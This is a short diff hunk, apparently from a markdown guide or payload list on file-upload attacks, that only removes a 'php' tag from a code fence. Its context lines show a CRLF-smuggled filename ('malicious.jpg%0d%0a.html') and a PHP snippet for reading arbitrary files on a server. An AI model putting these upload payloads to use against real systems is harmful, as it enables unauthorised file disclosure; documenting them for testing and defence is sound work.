@@ -6,6 +6,6 @@
 `filename="malicious.jpg%0d%0a.html"`
 
 Read arbitrary files from the server's filesystem:
-```php
+```
 <?php echo file_get_contents('/path/to/target/file'); ?>
 ```
